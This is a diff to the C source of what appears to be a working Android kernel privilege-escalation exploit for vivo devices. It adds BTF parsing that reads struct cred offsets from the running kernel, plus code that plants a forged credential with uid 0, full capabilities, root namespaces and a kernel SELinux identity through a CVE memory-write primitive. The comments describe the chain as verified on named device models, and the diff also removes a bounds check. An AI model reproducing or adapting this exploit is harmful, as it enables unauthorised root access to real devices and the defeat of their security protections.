@@ -125,13 +125,24 @@ static const char *trf(const char *rel)
 #define PANIC_ON_WARN_STATIC 0xffffffc00a1fac0cULL
 
 /*
- * cred layout: this kernel keeps the 4-byte atomic_t usage at offset 0, so
- * uid sits at 0x4 and the whole uid/gid block is 4 bytes lower than on a
- * 6.6/6.12 build.  euid therefore lands in the upper half of the word that
- * carries the rb_left target and needs its own zero plant (CRED_EUID_OFF).
+ * cred layout fallback.  This device asks the kernel for a 0xb8 byte
+ * struct cred, and the vivo 6.1.145 chain that is verified working on
+ * PD2571 uses that same layout: the 4-byte atomic_t usage at offset 0 is
+ * followed by 4 bytes of padding, so uid sits at 0x8, securebits at 0x28
+ * and the capability words at 0x2c..0x4c.  euid therefore lands in the
+ * upper half of the word that carries the rb_left target and needs its own
+ * zero plant (CRED_EUID_OFF).
+ *
+ * These are only the fallback for the case where /sys/kernel/btf/vmlinux
+ * cannot be read.  When it can be read, every offset comes from the
+ * running kernel instead.
  */
-#define CRED_UID_OFF 0x4ULL
-#define CRED_EUID_OFF 0x14ULL
+#define CRED_UID_OFF 0x8ULL
+#define CRED_EUID_OFF 0x18ULL
+#define CRED_EGID_OFF 0x1cULL
+#define CRED_FSUID_OFF 0x20ULL
+#define CRED_FSGID_OFF 0x24ULL
+#define CRED_SECUREBITS_OFF 0x28ULL
 
 /* task_struct layout (BTF). */
 #define OFF_TASK_CRED 0x838ULL
@@ -142,12 +153,13 @@ static const char *trf(const char *rel)
 /* cred internal offsets (BTF).  The CVE primitive is an 8-byte store, so
  * these must land on the exact field: writing one word too early here makes
  * cap_inheritable invalid and execve() returns EINVAL before anything runs.
- * On this build the caps are 8-byte aligned at 0x28..0x48. */
-#define OFF_CRED_CAP_INH 0x28ULL
-#define OFF_CRED_CAP_PERM 0x30ULL
-#define OFF_CRED_CAP_EFF 0x38ULL
-#define OFF_CRED_CAP_BSET 0x40ULL
-#define OFF_CRED_CAP_AMB 0x48ULL
+ * On this build the caps are 8-byte aligned at 0x2c..0x4c, right above the
+ * 4-byte securebits field. */
+#define OFF_CRED_CAP_INH 0x2cULL
+#define OFF_CRED_CAP_PERM 0x34ULL
+#define OFF_CRED_CAP_EFF 0x3cULL
+#define OFF_CRED_CAP_BSET 0x44ULL
+#define OFF_CRED_CAP_AMB 0x4cULL
 #define OFF_CRED_SECURITY 0x78ULL
 #define OFF_CRED_USER 0x80ULL
 #define OFF_CRED_USER_NS 0x88ULL
@@ -209,8 +221,523 @@ static unsigned long long g_child_task;
 static unsigned g_t_page_alloc, g_t_page_free;
 /* cred_jar object size, confirmed from /proc/slabinfo at start-up. */
 static unsigned long long g_cred_alloc = CRED_ALLOC;
+static unsigned long long g_cred_req_seen;
+
 
 static void logf(const char *fmt, ...);
+/* ===================== runtime BTF layout ===================== */
+
+/*
+ * The kernel ships its own type information at /sys/kernel/btf/vmlinux.
+ * Reading struct cred and struct task_struct straight out of it removes the
+ * last guesswork from the profile: every offset the fake cred depends on is
+ * taken from the running kernel instead of from a hand-derived table.
+ *
+ * This matters because the struct cred layout is not a constant across
+ * kernel families.  Upstream keeps a 4 byte secure_keyring (or padding)
+ * between usage and uid, so uid sits at +0x8, securebits at +0x28 and the
+ * capability words at +0x2c..+0x4c.  A profile that puts the capability
+ * words at +0x28 writes FULLCAP over securebits instead, which sets
+ * SECBIT_NOROOT and leaves every capability at 1: the child then looks like
+ * uid 0 but cannot do anything, and execve() refuses to run it.
+ */
+
+#define BTF_MAGIC 0xeb9fU
+
+enum btf_kind {
+    BTF_KIND_INT = 1, BTF_KIND_PTR = 2, BTF_KIND_ARRAY = 3,
+    BTF_KIND_STRUCT = 4, BTF_KIND_UNION = 5, BTF_KIND_ENUM = 6,
+    BTF_KIND_FWD = 7, BTF_KIND_TYPEDEF = 8, BTF_KIND_VOLATILE = 9,
+    BTF_KIND_CONST = 10, BTF_KIND_RESTRICT = 11, BTF_KIND_FUNC = 12,
+    BTF_KIND_FUNC_PROTO = 13, BTF_KIND_VAR = 14, BTF_KIND_DATASEC = 15,
+    BTF_KIND_FLOAT = 16, BTF_KIND_DECL_TAG = 17, BTF_KIND_TYPE_TAG = 18,
+    BTF_KIND_ENUM64 = 19
+};
+
+struct btf_file
+{
+    unsigned char *base;
+    size_t size;
+    const char *strs;
+    size_t strs_len;
+    const unsigned char *types;
+    size_t types_len;
+};
+
+static unsigned btf_u32(const unsigned char *p)
+{
+    unsigned v;
+
+    memcpy(&v, p, 4);
+    return v;
+}
+
+static int btf_open(struct btf_file *b)
+{
+    int fd;
+    struct stat st;
+    ssize_t got = 0;
+    unsigned magic, hdr_len, type_off, type_len, str_off, str_len;
+
+    memset(b, 0, sizeof(*b));
+    fd = open("/sys/kernel/btf/vmlinux", O_RDONLY);
+    if (fd < 0)
+        return -1;
+    if (fstat(fd, &st) || st.st_size < 28)
+    {
+        close(fd);
+        return -1;
+    }
+    b->base = malloc((size_t)st.st_size);
+    if (!b->base)
+    {
+        close(fd);
+        return -1;
+    }
+    while (got < st.st_size)
+    {
+        ssize_t r = read(fd, b->base + got, (size_t)st.st_size - got);
+
+        if (r <= 0)
+            break;
+        got += r;
+    }
+    close(fd);
+    if (got < 28)
+        goto fail;
+    b->size = (size_t)got;
+    /* struct btf_header { __u16 magic; __u8 version; __u8 flags;
+     * __u32 hdr_len, type_off, type_len, str_off, str_len; } */
+    magic = btf_u32(b->base) & 0xffff;
+    hdr_len = btf_u32(b->base + 4);
+    type_off = btf_u32(b->base + 8);
+    type_len = btf_u32(b->base + 12);
+    str_off = btf_u32(b->base + 16);
+    str_len = btf_u32(b->base + 20);
+    if (magic != BTF_MAGIC || b->base[2] != 1)
+        goto fail;
+    if ((size_t)hdr_len + type_off + type_len > b->size)
+        goto fail;
+    if ((size_t)hdr_len + str_off + str_len > b->size)
+        goto fail;
+    b->types = b->base + hdr_len + type_off;
+    b->types_len = type_len;
+    b->strs = (const char *)(b->base + hdr_len + str_off);
+    b->strs_len = str_len;
+    return 0;
+fail:
+    free(b->base);
+    memset(b, 0, sizeof(*b));
+    return -1;
+}
+
+static void btf_close(struct btf_file *b)
+{
+    free(b->base);
+    memset(b, 0, sizeof(*b));
+}
+
+static const char *btf_str(const struct btf_file *b, unsigned off)
+{
+    if (off >= b->strs_len)
+        return "";
+    return b->strs + off;
+}
+
+static unsigned btf_kind_of(unsigned info)
+{
+    return (info >> 24) & 0x1f;
+}
+
+static unsigned btf_vlen_of(unsigned info)
+{
+    return info & 0xffff;
+}
+
+/* Bytes a type adds after its 12 byte header. */
+static size_t btf_kind_extra(unsigned kind, unsigned vlen)
+{
+    switch (kind)
+    {
+    case BTF_KIND_INT:
+        return 4;
+    case BTF_KIND_PTR:
+    case BTF_KIND_FWD:
+    case BTF_KIND_TYPEDEF:
+    case BTF_KIND_VOLATILE:
+    case BTF_KIND_CONST:
+    case BTF_KIND_RESTRICT:
+    case BTF_KIND_FUNC:
+    case BTF_KIND_FLOAT:
+    case BTF_KIND_TYPE_TAG:
+        return 0;
+    case BTF_KIND_ARRAY:
+        return 12;
+    case BTF_KIND_STRUCT:
+    case BTF_KIND_UNION:
+        return (size_t)vlen * 12;
+    case BTF_KIND_ENUM:
+    case BTF_KIND_FUNC_PROTO:
+        return (size_t)vlen * 8;
+    case BTF_KIND_VAR:
+        return 4;
+    case BTF_KIND_DATASEC:
+    case BTF_KIND_ENUM64:
+        return (size_t)vlen * 12;
+    case BTF_KIND_DECL_TAG:
+        return 8;
+    default:
+        return 0;
+    }
+}
+
+/* The type header with the given id (ids are 1 based ordinals). */
+static const unsigned char *btf_type_by_id(const struct btf_file *b, unsigned id)
+{
+    size_t off = 0;
+    unsigned cur = 1;
+
+    while (off + 12 <= b->types_len)
+    {
+        const unsigned char *t = b->types + off;
+        unsigned info = btf_u32(t + 4);
+
+        if (cur == id)
+            return t;
+        off += 12 + btf_kind_extra(btf_kind_of(info), btf_vlen_of(info));
+        cur++;
+    }
+    return NULL;
+}
+
+/* Search the members of a struct/union, following anonymous members. */
+static int btf_scan_members(const struct btf_file *b, const unsigned char *t,
+                            const char *member, unsigned *out_off, int depth)
+{
+    unsigned info = btf_u32(t + 4);
+    unsigned vlen = btf_vlen_of(info);
+    unsigned kind = btf_kind_of(info);
+    const unsigned char *m = t + 12;
+    unsigned i;
+
+    if (kind != BTF_KIND_STRUCT && kind != BTF_KIND_UNION)
+        return -1;
+    for (i = 0; i < vlen; i++, m += 12)
+    {
+        const char *mn = btf_str(b, btf_u32(m));
+        unsigned moff = btf_u32(m + 8) / 8;
+        unsigned mid = btf_u32(m + 4);
+
+        if (!strcmp(mn, member))
+        {
+            *out_off = moff;
+            return 0;
+        }
+        if (depth > 0 && mn[0] == '\0')
+        {
+            const unsigned char *sub = btf_type_by_id(b, mid);
+
+            if (sub && !btf_scan_members(b, sub, member, out_off, depth - 1))
+                return 0;
+        }
+    }
+    return -1;
+}
+
+/* Byte offset of a named member of a named struct, -1 when absent. */
+static int btf_member_off(const struct btf_file *b, const char *type_name,
+                           const char *member, unsigned *out_off)
+{
+    size_t off = 0;
+
+    while (off + 12 <= b->types_len)
+    {
+        const unsigned char *t = b->types + off;
+        unsigned info = btf_u32(t + 4);
+        const char *nm = btf_str(b, btf_u32(t));
+
+        if ((btf_kind_of(info) == BTF_KIND_STRUCT ||
+             btf_kind_of(info) == BTF_KIND_UNION) &&
+            !strcmp(nm, type_name))
+            return btf_scan_members(b, t, member, out_off, 2);
+        off += 12 + btf_kind_extra(btf_kind_of(info), btf_vlen_of(info));
+    }
+    return -1;
+}
+
+/* Look up a member under any of several possible names. */
+static int btf_member_off_any(const struct btf_file *b, const char *type_name,
+                               const char *const *names, int nnames,
+                               unsigned *out_off)
+{
+    int i;
+
+    for (i = 0; i < nnames; i++)
+        if (!btf_member_off(b, type_name, names[i], out_off))
+            return 0;
+    return -1;
+}
+
+/* Size in bytes of a named struct, 0 when absent. */
+static unsigned btf_struct_size(const struct btf_file *b, const char *type_name)
+{
+    size_t off = 0;
+
+    while (off + 12 <= b->types_len)
+    {
+        const unsigned char *t = b->types + off;
+        unsigned info = btf_u32(t + 4);
+        const char *nm = btf_str(b, btf_u32(t));
+
+        if ((btf_kind_of(info) == BTF_KIND_STRUCT ||
+             btf_kind_of(info) == BTF_KIND_UNION) &&
+            !strcmp(nm, type_name))
+            return btf_u32(t + 8);
+        off += 12 + btf_kind_extra(btf_kind_of(info), btf_vlen_of(info));
+    }
+    return 0;
+}
+/* ===================== runtime layout ===================== */
+
+/*
+ * Everything the fake cred depends on, resolved from the running kernel.
+ *
+ * The compiled-in values are only a fallback.  The struct cred layout is
+ * not a constant across kernel families: upstream keeps a 4 byte
+ * secure_keyring (or padding) between usage and uid, so uid sits at +0x8,
+ * securebits at +0x28 and the capability words at +0x2c..+0x4c.  A profile
+ * that puts the capability words at +0x28 writes FULLCAP over securebits
+ * instead, which sets SECBIT_NOROOT and leaves every capability at 1 --
+ * the child then looks like uid 0 but cannot do anything, and execve()
+ * fails.
+ *
+ * That is exactly what happened on the iPA2453: the copied community
+ * profile for "6.1-android14-11" describes the Pixel GKI build, while this
+ * vivo kernel asks for a 0xb8 byte struct cred, which is the other family.
+ *
+ * So the offsets are read out of /sys/kernel/btf/vmlinux at run time.  A
+ * field the kernel does not have is not written at all.
+ */
+
+#define LAY_NONE 0xffffffffu
+
+struct cred_layout
+{
+    unsigned uid_off, euid_off, egid_off, fsuid_off, fsgid_off;
+    unsigned securebits_off;
+    unsigned cap_inh, cap_perm, cap_eff, cap_bset, cap_amb;
+    unsigned security_off, user_off, userns_off, ucounts_off, group_off;
+    unsigned cred_size;
+    unsigned task_cred_off;
+    unsigned timer_node_off;
+    int from_btf;
+};
+
+/* The fallback: what the vivo 6.1.145 chain that is verified working on
+ * PD2571 uses.  This device asks the kernel for the same 0xb8 byte
+ * struct cred, so the fallback matches this kernel. */
+static struct cred_layout g_lay = {
+    .uid_off = CRED_UID_OFF,
+    .euid_off = CRED_EUID_OFF,
+    .egid_off = CRED_EGID_OFF,
+    .fsuid_off = CRED_FSUID_OFF,
+    .fsgid_off = CRED_FSGID_OFF,
+    .securebits_off = CRED_SECUREBITS_OFF,
+    .cap_inh = OFF_CRED_CAP_INH,
+    .cap_perm = OFF_CRED_CAP_PERM,
+    .cap_eff = OFF_CRED_CAP_EFF,
+    .cap_bset = OFF_CRED_CAP_BSET,
+    .cap_amb = OFF_CRED_CAP_AMB,
+    .security_off = OFF_CRED_SECURITY,
+    .user_off = OFF_CRED_USER,
+    .userns_off = OFF_CRED_USER_NS,
+    .ucounts_off = OFF_CRED_UCOUNTS,
+    .group_off = OFF_CRED_GROUP_INFO,
+    .cred_size = CRED_SIZE,
+    .task_cred_off = OFF_TASK_CRED,
+    .timer_node_off = 0x78,
+    .from_btf = 0
+};
+
+static void layout_clear(struct cred_layout *L)
+{
+    memset(L, 0, sizeof(*L));
+    L->uid_off = L->euid_off = L->egid_off = LAY_NONE;
+    L->fsuid_off = L->fsgid_off = L->securebits_off = LAY_NONE;
+    L->cap_inh = L->cap_perm = L->cap_eff = LAY_NONE;
+    L->cap_bset = L->cap_amb = LAY_NONE;
+    L->security_off = L->user_off = L->userns_off = LAY_NONE;
+    L->ucounts_off = L->group_off = LAY_NONE;
+    L->cred_size = L->task_cred_off = L->timer_node_off = LAY_NONE;
+}
+
+/* Fill the layout from the kernel's own BTF.  Fields the kernel does not
+ * have are left as LAY_NONE and are then not written.  Returns 0 when the
+ * offsets the exploit cannot do without were found. */
+static int btf_fill_layout(struct cred_layout *L)
+{
+    struct btf_file b;
+    unsigned o;
+    int miss_cred = 0, miss_task = 0;
+
+    if (btf_open(&b))
+        return -1;
+    layout_clear(L);
+
+#define BTF_REQ(type, member, field, miss)          \
+    do                                                 \
+    {                                                  \
+        if (btf_member_off(&b, type, member, &o))      \
+            miss++;                                    \
+        else                                           \
+            L->field = o;                              \
+    } while (0)
+
+    BTF_REQ("cred", "uid", uid_off, miss_cred);
+    BTF_REQ("cred", "euid", euid_off, miss_cred);
+    BTF_REQ("cred", "egid", egid_off, miss_cred);
+    BTF_REQ("cred", "fsuid", fsuid_off, miss_cred);
+    BTF_REQ("cred", "fsgid", fsgid_off, miss_cred);
+    BTF_REQ("cred", "securebits", securebits_off, miss_cred);
+    BTF_REQ("cred", "cap_inheritable", cap_inh, miss_cred);
+    BTF_REQ("cred", "cap_permitted", cap_perm, miss_cred);
+    BTF_REQ("cred", "cap_effective", cap_eff, miss_cred);
+    BTF_REQ("cred", "cap_bset", cap_bset, miss_cred);
+    BTF_REQ("cred", "cap_ambient", cap_amb, miss_cred);
+    BTF_REQ("cred", "security", security_off, miss_cred);
+    BTF_REQ("cred", "user", user_off, miss_cred);
+    BTF_REQ("cred", "user_ns", userns_off, miss_cred);
+    BTF_REQ("cred", "ucounts", ucounts_off, miss_cred);
+    BTF_REQ("cred", "group_info", group_off, miss_cred);
+    BTF_REQ("task_struct", "cred", task_cred_off, miss_task);
+    /*
+     * The rb_node inside struct k_itimer is called "it" on the 6.x
+     * kernels and "node" on some vendor builds; take whichever this
+     * kernel has.  Getting this wrong would move the fake cred by
+     * 0x78 bytes and every write would land in the wrong place.
+     */
+    {
+        static const char *const names[] = {"it", "node"};
+
+        if (btf_member_off_any(&b, "k_itimer", names, 2, &o))
+            miss_cred++;
+        else
+            L->timer_node_off = o;
+    }
+
+    L->cred_size = btf_struct_size(&b, "cred");
+    L->from_btf = 1;
+    btf_close(&b);
+#undef BTF_REQ
+    /* The capability words and the uid are the ones the exploit cannot do
+     * without; a missing keyring field only means that field is not
+     * written. */
+    if (miss_task || L->uid_off == LAY_NONE || L->euid_off == LAY_NONE ||
+        L->cap_eff == LAY_NONE)
+        return -1;
+    return 0;
+}
+
+/*
+ * A layout that does not have this shape cannot be used: the capability
+ * words have to sit above securebits, otherwise FULLCAP lands on
+ * securebits and the child loses every capability.  Refuse instead of
+ * writing a broken cred.
+ */
+static int layout_sane(const struct cred_layout *L)
+{
+    unsigned c[5];
+    int i;
+
+    c[0] = L->cap_inh;
+    c[1] = L->cap_perm;
+    c[2] = L->cap_eff;
+    c[3] = L->cap_bset;
+    c[4] = L->cap_amb;
+    if (L->uid_off == LAY_NONE || L->euid_off == LAY_NONE ||
+        L->securebits_off == LAY_NONE)
+        return 0;
+    if (!(L->uid_off < L->euid_off && L->euid_off < L->securebits_off &&
+          L->securebits_off < L->cap_inh))
+        return 0;
+    for (i = 0; i < 5; i++)
+        if (c[i] == LAY_NONE || (i && c[i] <= c[i - 1]))
+            return 0;
+    return 1;
+}
+
+static void btf_dump_layout(const struct cred_layout *L, const char *tag)
+{
+    logf("[%s] uid=%#x euid=%#x egid=%#x fsuid=%#x fsgid=%#x securebits=%#x\n",
+         tag, L->uid_off, L->euid_off, L->egid_off, L->fsuid_off,
+         L->fsgid_off, L->securebits_off);
+    logf("[%s] cap=%#x/%#x/%#x/%#x/%#x\n", tag, L->cap_inh, L->cap_perm,
+         L->cap_eff, L->cap_bset, L->cap_amb);
+    logf("[%s] user=%#x userns=%#x ucounts=%#x group=%#x security=%#x\n",
+         tag, L->user_off, L->userns_off, L->ucounts_off, L->group_off,
+         L->security_off);
+    logf("[%s] cred_size=%#x task_cred_off=%#x timer_node_off=%#x\n", tag,
+         L->cred_size, L->task_cred_off, L->timer_node_off);
+}
+
+/*
+ * The two known struct cred families.  They differ in the width of the
+ * usage/secure_keyring prefix and in where the capability words sit, and
+ * they have different sizes, so the size the kernel asks for in the kmem
+ * trace identifies the family even when BTF is not readable.
+ *
+ *   0xb0: 6.1-android14-11 as shipped on the Pixel GKI
+ *   0xb8: what the vivo 6.1.145 chain that is verified working uses
+ */
+struct layout_set
+{
+    unsigned cred_size;
+    unsigned uid_off, euid_off, egid_off, fsuid_off, fsgid_off;
+    unsigned securebits_off;
+    unsigned cap_inh, cap_perm, cap_eff, cap_bset, cap_amb;
+    unsigned security_off, user_off, userns_off, ucounts_off, group_off;
+};
+
+static const struct layout_set g_layouts[] = {
+    { 0xb0, 0x4, 0x14, 0x18, 0x1c, 0x20, 0x24,
+      0x28, 0x30, 0x38, 0x40, 0x48,
+      0x78, 0x80, 0x88, 0x90, 0x98 },
+    { 0xb8, 0x8, 0x18, 0x1c, 0x20, 0x24, 0x28,
+      0x2c, 0x34, 0x3c, 0x44, 0x4c,
+      0x78, 0x80, 0x88, 0x90, 0x98 },
+};
+
+static const struct layout_set *layout_for_size(unsigned long long sz)
+{
+    size_t i;
+
+    for (i = 0; i < sizeof(g_layouts) / sizeof(g_layouts[0]); i++)
+        if (g_layouts[i].cred_size == sz)
+            return &g_layouts[i];
+    return NULL;
+}
+
+static void layout_apply(const struct layout_set *s)
+{
+    g_lay.uid_off = s->uid_off;
+    g_lay.euid_off = s->euid_off;
+    g_lay.egid_off = s->egid_off;
+    g_lay.fsuid_off = s->fsuid_off;
+    g_lay.fsgid_off = s->fsgid_off;
+    g_lay.securebits_off = s->securebits_off;
+    g_lay.cap_inh = s->cap_inh;
+    g_lay.cap_perm = s->cap_perm;
+    g_lay.cap_eff = s->cap_eff;
+    g_lay.cap_bset = s->cap_bset;
+    g_lay.cap_amb = s->cap_amb;
+    g_lay.security_off = s->security_off;
+    g_lay.user_off = s->user_off;
+    g_lay.userns_off = s->userns_off;
+    g_lay.ucounts_off = s->ucounts_off;
+    g_lay.group_off = s->group_off;
+    g_lay.cred_size = s->cred_size;
+}
+
 
 static void slab_usage(const char *tag)
 {
@@ -438,6 +965,7 @@ static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
          * accept either so the profile does not depend on that guess. */
         if (u64(b, i + 8) != CRED_REQ_A && u64(b, i + 8) != CRED_REQ_B)
             continue;
+        g_cred_req_seen = u64(b, i + 8);
         site = u64(b, i - 8);
         if (!is_kernel_ptr(site))
             continue;
@@ -1728,7 +2256,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         target = g_rel_static + g_slide + g_rel_off;
 
     {
-        size_t off = (size_t)((V & 0x1fff) + 0x78);
+        size_t off = (size_t)((V & 0x1fff) + g_lay.timer_node_off);
 
         payload = malloc(SOCKBUF);
         if (!payload)
@@ -1746,7 +2274,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
                                        0x100, 0x0};
             int fit = 0;
 
-            if (off + CRED_SIZE > 0x2000)
+            if (off + g_lay.cred_size > 0x2000)
             {
                 logf("[-] plant%d fake cred spills off=%#zx; retryable\n",
                      tag, off);
@@ -1764,7 +2292,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
 
                 if (b + 0x40 > 0x2000)
                     continue;
-                if (b + 0x40 <= off || off + CRED_SIZE <= b)
+                if (b + 0x40 <= off || off + g_lay.cred_size <= b)
                 {
                     blob = b;
                     fit = 1;
@@ -1781,48 +2309,67 @@ static void run_plant(unsigned long long target, int tag, int mode,
                 res->retry = 1;
                 return;
             }
-            build_payload(payload, off, V + 0x78, target);
+#define LAY_WRITE(field, value)\
+    do\
+    {\
+        if (g_lay.field != LAY_NONE)\
+            *(unsigned long long *)(payload + off + g_lay.field) = (value);\
+    } while (0)
+
+/* A 4-byte id or the securebits word; a field the kernel does not have is
+ * left alone instead of being written with a neighbouring value. */
+#define LAY_ZERO4(field)\
+    do\
+    {\
+        if (g_lay.field != LAY_NONE)\
+            *(unsigned int *)(payload + off + g_lay.field) = 0;\
+    } while (0)
+
+            build_payload(payload, off, V + g_lay.timer_node_off, target);
             /*
-             * Word grid of this build's struct cred (usage is a 4-byte
-             * atomic_t at 0x0, so uid is at 0x4 and the uid/gid block sits 4
-             * bytes lower than on a 6.6 build):
+             * The first 24 bytes of the fake cred are the fake rb_node:
              *
-             *   c[0] 0x00  usage(4) | uid(4)
-             *   c[1] 0x08  gid(4)  | suid(4)     <- rb_right, dirtied by erase
-             *   c[2] 0x10  sgid(4) | euid(4)     <- rb_left, holds the target
-             *   c[3] 0x18  egid(4) | fsuid(4)
-             *   c[4] 0x20  fsgid(4)| securebits
-             *   c[5] 0x28  cap_inheritable (rewritten with FULLCAP below)
+             *   c[0] 0x00  __rb_parent_color   <- the node address
+             *   c[1] 0x08  rb_right             <- dirtied by rb_erase
+             *   c[2] 0x10  rb_left              <- holds the write target
              *
-             * build_payload() puts the node address (c[0]) and the write
-             * target (c[2]) there, so uid/egid/fsuid/fsgid/securebits come
-             * out zero on their own, while gid/suid keep the erased value and
-             * sgid/euid keep the target address.  The later fake_uid and
-             * fake_euid zero plants repair exactly those two fields.
+             * so uid/gid and suid/sgid keep whatever the erase leaves there.
+             * The later fake_uid and fake_euid zero plants repair exactly
+             * those two words.  Every other id and the securebits word are
+             * cleared here, at the offsets the running kernel reports.  With
+             * the 0xb8 byte struct cred of this device that is
+             *
+             *   euid 0x18  egid 0x1c  fsuid 0x20  fsgid 0x24  securebits 0x28
+             *
+             * with the capability words at 0x2c..0x4c.  securebits has to
+             * end up zero: FULLCAP written over it sets SECBIT_NOROOT and
+             * the child then looks like uid 0 while holding no capability
+             * at all.
              */
-            c[3] = 0; /* egid/fsuid */
-            c[4] = 0; /* fsgid/securebits */
-            c[5] = 0; /* cap_inheritable, overwritten right below */
+            LAY_ZERO4(euid_off);
+            LAY_ZERO4(egid_off);
+            LAY_ZERO4(fsuid_off);
+            LAY_ZERO4(fsgid_off);
+            LAY_ZERO4(securebits_off);
             /* The cap words and the refcounted sub-objects move between
-             * builds; this image keeps them 8-byte aligned at 0x28..0x48.
+             * between builds; this image keeps them 8-byte aligned at 0x2c..0x4c.
              * Writing one word early leaves cap_inheritable invalid and
              * execve() returns EINVAL before ksud can run, so re-derive these
              * from BTF for every new build rather than copying them over. */
-            *(unsigned long long *)(payload + off + OFF_CRED_CAP_INH) = FULLCAP;
-            *(unsigned long long *)(payload + off + OFF_CRED_CAP_PERM) = FULLCAP;
-            *(unsigned long long *)(payload + off + OFF_CRED_CAP_EFF) = FULLCAP;
-            *(unsigned long long *)(payload + off + OFF_CRED_CAP_BSET) = FULLCAP;
-            *(unsigned long long *)(payload + off + OFF_CRED_CAP_AMB) = FULLCAP;
-            *(unsigned long long *)(payload + off + OFF_CRED_SECURITY) =
-                page + blob; /* security */
-            *(unsigned long long *)(payload + off + OFF_CRED_USER) =
-                ROOT_USER_STATIC + g_slide;
-            *(unsigned long long *)(payload + off + OFF_CRED_USER_NS) =
-                INIT_USER_NS_STATIC + g_slide;
-            *(unsigned long long *)(payload + off + OFF_CRED_UCOUNTS) =
-                INIT_UCOUNTS_STATIC + g_slide;
-            *(unsigned long long *)(payload + off + OFF_CRED_GROUP_INFO) =
-                INIT_GROUPS_STATIC + g_slide;
+            /* The capability words and the refcounted sub-objects move
+             * between builds.  Each one is written at the offset the
+             * running kernel reports; a field this kernel does not have is
+             * not written at all. */
+            LAY_WRITE(cap_inh, FULLCAP);
+            LAY_WRITE(cap_perm, FULLCAP);
+            LAY_WRITE(cap_eff, FULLCAP);
+            LAY_WRITE(cap_bset, FULLCAP);
+            LAY_WRITE(cap_amb, FULLCAP);
+            LAY_WRITE(security_off, page + blob);
+            LAY_WRITE(user_off, ROOT_USER_STATIC + g_slide);
+            LAY_WRITE(userns_off, INIT_USER_NS_STATIC + g_slide);
+            LAY_WRITE(ucounts_off, INIT_UCOUNTS_STATIC + g_slide);
+            LAY_WRITE(group_off, INIT_GROUPS_STATIC + g_slide);
             *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF) =
                 SELINUX_SID_KERNEL;
             *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF + 4) =
@@ -1837,7 +2384,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         slab_usage("pre-exec");
         logf("[+] plant%d V=%#llx A=%#llx pfn=%#llx slab=%#llx slide=%#llx "
              "recs=%d slab_own=%d/32 base=%#llx\n",
-             tag, V, V + 0x78, pfn, slab_pfn, g_slide, nrec, slab_own,
+             tag, V, V + g_lay.timer_node_off, pfn, slab_pfn, g_slide, nrec, slab_own,
              g_base);
     }
 
@@ -2003,7 +2550,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     waitpid(T, &st, 0);
     kill_target_group(T);
     logf("[+] plant%d reaped status=%#x\n", tag, st);
-    res->A = V + 0x78;
+    res->A = V + g_lay.timer_node_off;
     res->ok = 1;
     logf("[+] plant%d write mode=%s target=%#llx\n", tag,
          mode == 2 ? "fake" : "zero", target);
@@ -2137,6 +2684,42 @@ static int wait_child_main(const char *mode)
     rep.uid = (int)syscall(SYS_getuid);
     rep.euid = (int)syscall(SYS_geteuid);
     logf("[child] woke uid=%d euid=%d\n", rep.uid, rep.euid);
+    logf("[child] woke uid=%d euid=%d\n", rep.uid, rep.euid);
+    /* Drop the report in a file as well: when the pipe breaks (the child
+     * dies, or the write is lost) this file is the only evidence left. */
+    {
+        int rf = open("/data/local/tmp/child_report.bin",
+                      O_WRONLY | O_CREAT | O_TRUNC, 0644);
+
+        if (rf >= 0)
+        {
+            (void)write(rf, &rep, sizeof(rep));
+            close(rf);
+        }
+    }
+    {
+        FILE *f = fopen("/proc/self/status", "r");
+        char ln[256];
+        /* The same lines go to a file: when the pipe breaks this is the
+         * only record of what the child actually looked like. */
+        FILE *sf = fopen("/data/local/tmp/child_status.txt", "w");
+
+        if (f)
+        {
+            while (fgets(ln, sizeof(ln), f))
+                if (!strncmp(ln, "Uid:", 4) || !strncmp(ln, "Gid:", 4) ||
+                    !strncmp(ln, "Cap", 3) || !strncmp(ln, "Seccomp:", 8))
+                {
+                    logf("[child] %s", ln);
+                    if (sf)
+                        fputs(ln, sf);
+                }
+            fclose(f);
+        }
+        if (sf)
+            fclose(sf);
+    }
+
     if (rep.uid != 0)
     {
         rep.setuid_ret = -1;
@@ -2164,6 +2747,21 @@ static int wait_child_main(const char *mode)
         int fl = 0;
         int ef = 0;
         logf("[childdiag] uid=%d euid=%d\n", rep.uid, rep.euid);
+        /*
+         * The report goes out first.  Everything below it - the selinux
+         * write, the worker - can still take this process down with a
+         * signal, and the parent needs to know that the cred landed
+         * before that happens.
+         */
+        errno = 0;
+        {
+            ssize_t rw = write(4, &rep, sizeof(rep));
+            int re = errno;
+
+            logf("[childdiag] write_report=%zd errno=%d\n", rw, re);
+            if (rw == (ssize_t)sizeof(rep))
+                fl |= 2;
+        }
         {
             int sf = open("/sys/fs/selinux/enforce", O_WRONLY);
 
@@ -2179,15 +2777,6 @@ static int wait_child_main(const char *mode)
             }
             else
                 ef = errno & 0x3f;
-        }
-        errno = 0;
-        {
-            ssize_t rw = write(4, &rep, sizeof(rep));
-            int re = errno;
-
-            logf("[childdiag] write_report=%zd errno=%d\n", rw, re);
-            if (rw == (ssize_t)sizeof(rep))
-                fl |= 2;
         }
         close(4);
         logf("[fake] child uid=%d euid=%d; forking worker\n",
@@ -2253,6 +2842,17 @@ static int wait_child_main(const char *mode)
     }
     (void)write(4, &rep, sizeof(rep));
     close(4);
+    /* The same report to the file, now with the setuid result in it. */
+    {
+        int rf = open("/data/local/tmp/child_report.bin",
+                      O_WRONLY | O_CREAT | O_TRUNC, 0644);
+
+        if (rf >= 0)
+        {
+            (void)write(rf, &rep, sizeof(rep));
+            close(rf);
+        }
+    }
     logf("[child] setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
          rep.setuid_ret, rep.setuid_errno, rep.ruid, rep.reuid, rep.rsuid);
     if (rep.setuid_ret != 0)
@@ -2464,14 +3064,6 @@ static int pf_probe_sites(struct pf_site *out, int max)
     waitpid(p, NULL, 0);
     trace_stop();
     n = read_cpu(g_cpu, raw, 8u << 20);
-    if (n <= 0)
-    {
-        /* read_cpu() returns -1 when the ring cannot be opened; casting that
-         * into a size_t bound would turn it into a huge value and walk off
-         * the end of the buffer. */
-        free(raw);
-        return 0;
-    }
     for (size_t i = 8; i + 32 <= (size_t)n && cnt < max; i += 4)
     {
